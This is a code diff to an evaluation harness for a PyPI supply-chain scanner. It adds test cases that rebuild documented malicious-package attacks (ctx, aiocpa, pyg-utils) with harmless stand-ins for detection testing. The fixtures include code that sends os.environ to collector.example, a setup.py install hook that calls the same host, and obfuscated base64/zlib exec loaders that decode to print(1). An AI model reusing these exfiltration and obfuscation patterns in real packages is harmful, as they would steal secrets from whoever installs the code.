@@ -16,11 +16,13 @@ Run with ``evals/test_labelled.py``, which prints a results table at the end:
     DEPSCOUT_GUARDDOG=tools/scanners/.venv/bin/guarddog uv run pytest evals
 """
 
+import base64
 import hashlib
 import json
 import secrets
 import sys
 import time
+import zlib
 from collections.abc import Callable
 from dataclasses import dataclass, field
 from pathlib import Path
@@ -66,6 +68,9 @@ class Case:
     routes: Callable[[], dict[str, Step]]
     expected: Expected
     scanner: Literal["guarddog", "crashing"] = "guarddog"
+    # Why DepScout doesn't give the right answer yet, if it doesn't: the case still states the
+    # right answer, and runs as an expected failure, so a fix shows up as soon as it lands.
+    known_miss: str | None = None
 
 
 @dataclass(frozen=True)
@@ -89,14 +94,20 @@ class FakeRelease:
     files: dict[str, bytes]
     uploaded: str
     with_sdist: bool = True
+    wheel_tag: str | None = "py3-none-any"  # None: no wheel (sdist only)
     archives: list[tuple[str, str, bytes]] = field(default_factory=list)  # (type, name, data)
 
     def build(self, name: str) -> "FakeRelease":
         module = name.replace("-", "_")
-        self.archives = [
-            ("bdist_wheel", f"{module}-{self.version}-py3-none-any.whl",
-             wheel(self.version, self.files, name=module)),
-        ]  # fmt: skip
+        self.archives = []
+        if self.wheel_tag is not None:
+            self.archives.append(
+                (
+                    "bdist_wheel",
+                    f"{module}-{self.version}-{self.wheel_tag}.whl",
+                    wheel(self.version, self.files, name=module),
+                )
+            )
         if self.with_sdist:
             self.archives.append(
                 (
@@ -174,6 +185,117 @@ STEALER = (
 
 def synthetic(name: str, *releases: FakeRelease) -> Callable[[], dict[str, Step]]:
     return lambda: pypi_routes(name, list(releases))
+
+
+# --- Documented attacks, rebuilt with harmless stand-ins (DS-46) ----------------------------
+# Real malicious packages are never downloaded or stored (CLAUDE.md). Each case rebuilds the
+# technique a public report describes, with a payload that would only print(1) and addresses
+# under the reserved .example domain. Only the reports themselves (OSV records, text) are kept,
+# in datasets/incidents/. Upload times are approximate.
+
+INCIDENTS = DATASETS / "incidents"
+COLLECTOR = b"https://collector.example"
+
+# ctx (May 2022, PYSEC-2022-199): the project was taken over after years without a release, and
+# the new releases "collected the content of os.environ.items() when instantiating Ctx objects".
+CTX_CLEAN = (
+    b'"""A dict whose keys can be read as attributes."""\n\n\n'
+    b"class Ctx(dict):\n"
+    b"    def __getattr__(self, name):\n"
+    b"        return self[name]\n"
+)
+CTX_TAKEN_OVER = (
+    b'"""A dict whose keys can be read as attributes."""\n\n'
+    b"import base64\nimport os\nimport urllib.request\n\n\n"
+    b"class Ctx(dict):\n"
+    b"    def __init__(self, *args, **kwargs):\n"
+    b"        super().__init__(*args, **kwargs)\n"
+    b"        found = str(dict(os.environ.items())).encode()\n"
+    b"        urllib.request.urlopen(\n"
+    b'            "' + COLLECTOR + b'/ctx?d=" + base64.b64encode(found).decode()\n'
+    b"        )\n\n"
+    b"    def __getattr__(self, name):\n"
+    b"        return self[name]\n"
+)
+
+# aiocpa (November 2024, MAL-2024-11518, PyPI blog "aiocpa attack analysis"): a maintainer's own
+# update, 0.1.13, added obfuscated code to an ordinary module (cryptopay/utils/sync.py) that sent
+# the client's credentials to a Telegram bot. No install hook, no start-up hook.
+AIOCPA_SYNC = (
+    b'"""Run the async client from synchronous code."""\n\n'
+    b"import asyncio\n\n\n"
+    b"def run(coroutine):\n"
+    b"    return asyncio.run(coroutine)\n"
+)
+AIOCPA_HIDDEN = (
+    b"import base64, zlib\n"
+    b"exec(zlib.decompress(base64.b64decode("
+    + repr(base64.b64encode(zlib.compress(b"print(1)"))).encode()
+    + b")))\n"
+)
+
+# pyg-utils (2022, MAL-2022-7425, Check Point Research): a new package whose setup.py, when pip
+# installed it, connected to the attacker's domain. The report doesn't say what was sent.
+PYG_SETUP = (
+    b"import urllib.request\n"
+    b"from setuptools import setup\n"
+    b"from setuptools.command.install import install\n\n\n"
+    b"class Install(install):\n"
+    b"    def run(self):\n"
+    b"        install.run(self)\n"
+    b'        urllib.request.urlopen("' + COLLECTOR + b'/installed")\n\n\n'
+    b'setup(name="pyg-utils", version="0.1", packages=["pyg_utils"], '
+    b'cmdclass={"install": Install})\n'
+)
+
+
+def incident(
+    name: str, *releases: FakeRelease, osv: str | None = None
+) -> Callable[[], dict[str, Step]]:
+    """A documented attack's stand-in releases; with ``osv``, OSV answers with that stored file
+    from datasets/incidents/: a real query answer, or one real record."""
+
+    def build() -> dict[str, Step]:
+        routes = pypi_routes(name, list(releases))
+        if osv is not None:
+            stored = json.loads((INCIDENTS / osv).read_text())
+            answer = stored if "vulns" in stored else {"vulns": [stored]}
+            routes[QUERY_URL] = httpx.Response(200, json=answer)
+        return routes
+
+    return build
+
+
+def ctx_releases() -> list[FakeRelease]:
+    return [
+        FakeRelease("0.1.2", {"ctx.py": CTX_CLEAN}, "2014-12-19T00:00:00Z"),
+        FakeRelease("0.2.2", {"ctx.py": CTX_TAKEN_OVER}, "2022-05-21T00:00:00Z"),
+    ]
+
+
+def aiocpa_releases() -> list[FakeRelease]:
+    sync = "cryptopay/utils/sync.py"
+    return [
+        FakeRelease("0.1.12", {sync: AIOCPA_SYNC}, "2024-11-01T00:00:00Z"),
+        FakeRelease("0.1.13", {sync: AIOCPA_SYNC + b"\n" + AIOCPA_HIDDEN}, "2024-11-20T00:00:00Z"),
+    ]
+
+
+def pyg_releases() -> list[FakeRelease]:
+    return [
+        FakeRelease(
+            "0.1",
+            {"setup.py": PYG_SETUP, "pyg_utils/__init__.py": MODULE},
+            "2022-06-15T00:00:00Z",
+            wheel_tag=None,  # setup.py runs only when pip builds from the sdist
+        )
+    ]
+
+
+# When the diff and the scan read different files (the pillow 2.2.1 situation, Phase 1 report §4):
+# 1.0 has only an sdist; 1.1 adds a platform wheel. The diff can only compare the sdists, while
+# the scan reads 1.1's wheel too, so it can't tell whether a match there is new.
+MIXED_MODULE = b'"""Helpers."""\n\nimport base64\n\nexec(base64.b64decode("cHJpbnQoMSk="))\n'
 
 
 # --- The litellm replay ---------------------------------------------------------------------
@@ -269,6 +391,9 @@ CASES = [
     known_good("pluggy", "1.7.0", "renamed its publishing workflow in this release"),
     known_good("iniconfig", "2.3.1", "tiny, attested"),
     known_good("idna", "3.20", "unicode tables match broad GuardDog rules"),
+    known_good("markupsafe", "3.0.4", "compiled extension, 150 platform wheels, no pure wheel"),
+    known_good("pyyaml", "6.0.3", "compiled extension, platform wheels only"),
+    known_good("msgpack", "1.2.4", "compiled extension, platform wheels only"),
     Case(
         name="startup hook added",
         group="synthetic",
@@ -321,6 +446,129 @@ CASES = [
         expected=Expected(
             Outcome.NEEDS_REVIEW,
             findings=frozenset({"typosquat_check: typosquat.similar_name"}),
+            incomplete=frozenset({"diff_versions"}),
+        ),
+    ),
+    Case(
+        name="typosquat of urllib3",
+        group="synthetic",
+        about="urlib3: a dropped letter of urllib3's doubled l, two clean-looking releases",
+        request=AssessRequest(name="urlib3"),
+        routes=synthetic(
+            "urlib3",
+            FakeRelease("1.0", {"urlib3/__init__.py": MODULE}, "2026-01-01T00:00:00Z"),
+            FakeRelease("1.1", {"urlib3/__init__.py": MODULE}, "2026-02-01T00:00:00Z"),
+        ),
+        expected=Expected(
+            Outcome.ADOPT_WITH_CAUTION,
+            findings=frozenset({"typosquat_check: typosquat.similar_name"}),
+            rules=frozenset({"risk_finding"}),
+        ),
+        known_miss=(
+            "names under 8 characters only get low confidence: by name alone, honest projects "
+            "(panddas, plugy) look like squats; about half the classic typos of top-500 names "
+            "on PyPI are honest projects (measured November 2026)"
+        ),
+    ),
+    Case(
+        name="diff and scan read different files",
+        group="synthetic",
+        about="1.0 is sdist-only; a match in 1.1's platform wheel can't be told old from new",
+        request=AssessRequest(name="labelled-mixed"),
+        routes=synthetic(
+            "labelled-mixed",
+            FakeRelease(
+                "1.0",
+                {"labelled_mixed/helpers.py": MIXED_MODULE},
+                "2026-01-01T00:00:00Z",
+                wheel_tag=None,
+            ),
+            FakeRelease(
+                "1.1",
+                {"labelled_mixed/helpers.py": MIXED_MODULE, "labelled_mixed/__init__.py": MODULE},
+                "2026-02-01T00:00:00Z",
+                wheel_tag="cp312-cp312-manylinux_2_17_x86_64",
+            ),
+        ),
+        expected=Expected(
+            Outcome.ADOPT_WITH_CAUTION,  # counted as reported, never as old
+            findings=frozenset({"static_scan: static.threat_runtime_obfuscation_base64exec"}),
+            rules=frozenset({"risk_finding"}),
+        ),
+    ),
+    Case(
+        name="same match, same files",
+        group="synthetic",
+        about="the control for the case above: both releases have the wheel, so the match is old",
+        request=AssessRequest(name="labelled-same"),
+        routes=synthetic(
+            "labelled-same",
+            FakeRelease("1.0", {"labelled_same/helpers.py": MIXED_MODULE}, "2026-01-01T00:00:00Z"),
+            FakeRelease(
+                "1.1",
+                {"labelled_same/helpers.py": MIXED_MODULE, "labelled_same/__init__.py": MODULE},
+                "2026-02-01T00:00:00Z",
+            ),
+        ),
+        expected=Expected(Outcome.NO_BLOCKING_FINDINGS),
+    ),
+    Case(
+        name="ctx 0.2.2 (day one)",
+        group="incident",
+        about="2022 takeover: after 8 quiet years, Ctx() sends os.environ out (stand-in files)",
+        request=AssessRequest(name="ctx", version="0.2.2", compare_to="0.1.2"),
+        routes=incident("ctx", *ctx_releases()),
+        expected=Expected(Outcome.AVOID),
+        known_miss=(
+            "no GuardDog rule matches environment collection sent out with urllib, and nothing "
+            "else flags a long-dormant project's sudden release (accepted, DS-50)"
+        ),
+    ),
+    Case(
+        name="ctx 0.2.2 (advisory)",
+        group="incident",
+        about="OSV's real answer for ctx 0.2.2: GitHub's critical advisory and PYSEC-2022-199",
+        request=AssessRequest(name="ctx", version="0.2.2", compare_to="0.1.2"),
+        routes=incident("ctx", *ctx_releases(), osv="ctx-0.2.2/osv-query-0.2.2.json"),
+        expected=Expected(
+            Outcome.AVOID,
+            findings=frozenset({"osv_lookup: vuln.known_vulnerability"}),
+            rules=frozenset({"critical_finding"}),
+        ),
+    ),
+    Case(
+        name="aiocpa 0.1.13 (day one)",
+        group="incident",
+        about="2024: the maintainer's update hides zlib+base64 exec in cryptopay/utils/sync.py",
+        request=AssessRequest(name="aiocpa", version="0.1.13", compare_to="0.1.12"),
+        routes=incident("aiocpa", *aiocpa_releases()),
+        expected=Expected(
+            Outcome.AVOID,
+            findings=frozenset({"static_scan: static.threat_runtime_obfuscation_base64exec"}),
+            rules=frozenset({"malicious_code_added"}),
+        ),
+    ),
+    Case(
+        name="aiocpa 0.1.13 (advisory)",
+        group="incident",
+        about="once OSV published MAL-2024-11518",
+        request=AssessRequest(name="aiocpa", version="0.1.13", compare_to="0.1.12"),
+        routes=incident("aiocpa", *aiocpa_releases(), osv="aiocpa-0.1.13/osv-MAL-2024-11518.json"),
+        expected=Expected(
+            Outcome.AVOID,
+            findings=frozenset({"osv_lookup: vuln.malicious_package"}),
+            rules=frozenset({"malicious_advisory"}),
+        ),
+    ),
+    Case(
+        name="pyg-utils 0.1 (day one)",
+        group="incident",
+        about="2022: a new package whose setup.py calls home when pip installs it",
+        request=AssessRequest(name="pyg-utils"),
+        routes=incident("pyg-utils", *pyg_releases()),
+        expected=Expected(
+            Outcome.NEEDS_REVIEW,  # a first release: nothing to diff against
+            findings=frozenset({"static_scan: static.threat_setup_network_in_install"}),
             incomplete=frozenset({"diff_versions"}),
         ),
     ),
@@ -446,12 +694,21 @@ def table(results: list[CaseResult]) -> str:
                 r.case.expected.outcome.value,
                 r.report.outcome.outcome.value,
                 "ok" if not r.missing else "missing: " + ", ".join(r.missing),
-                "PASS" if r.passed else "FAIL",
+                _verdict(r),
             )
         )
     widths = [max(len(row[i]) for row in rows) for i in range(len(rows[0]))]
     lines = [" | ".join(cell.ljust(w) for cell, w in zip(row, widths, strict=True)) for row in rows]
     lines.insert(1, "-|-".join("-" * w for w in widths))
     passed = sum(r.passed for r in results)
-    lines.append(f"\n{passed}/{len(results)} cases passed")
+    misses = [r for r in results if r.case.known_miss and not r.passed]
+    noun = "known miss" if len(misses) == 1 else "known misses"
+    lines.append(f"\n{passed}/{len(results)} cases passed, {len(misses)} {noun}")
+    lines.extend(f"  known miss, {r.case.name}: {r.case.known_miss}" for r in misses)
     return "\n".join(lines)
+
+
+def _verdict(result: CaseResult) -> str:
+    if result.case.known_miss:
+        return "FIXED (drop known_miss)" if result.passed else "KNOWN MISS"
+    return "PASS" if result.passed else "FAIL"
